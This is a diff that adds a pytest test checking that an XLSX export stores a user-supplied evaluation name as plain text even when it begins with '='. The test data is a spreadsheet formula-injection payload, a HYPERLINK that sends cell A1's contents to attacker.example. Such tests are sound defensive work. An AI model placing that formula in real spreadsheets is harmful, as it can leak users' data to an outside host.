@@ -208,3 +208,24 @@ def _addr(col: int, row: int) -> str:
     from openpyxl.utils import get_column_letter
 
     return f"{get_column_letter(col)}{row}"
+
+
+def test_xlsx_user_text_is_never_a_formula(tmp_path: Path) -> None:
+    """수식 주입: 평가명이 '='로 시작해도 텍스트로 들어가고, 계산 수식은 그대로다."""
+    inp = load_input(EXAMPLE)
+    evil = '=HYPERLINK("http://attacker.example/?"&A1,"click")'
+    inp = inp.model_copy(update={"meta": inp.meta.model_copy(update={"name": evil})})
+    path = export_xlsx(evaluate_full(inp), tmp_path / "evil.xlsx")
+    wb = load_workbook(path)
+    found = False
+    for ws in wb.worksheets:
+        for row in ws.iter_rows():
+            for cell in row:
+                if cell.value == evil:
+                    found = True
+                    assert cell.data_type == "s", f"{ws.title}!{cell.coordinate}"
+    assert found
+    # 계산은 여전히 수식으로 다시 계산된다
+    assert any(
+        c.data_type == "f" for row in wb[CALC].iter_rows() for c in row if c.value is not None
+    )
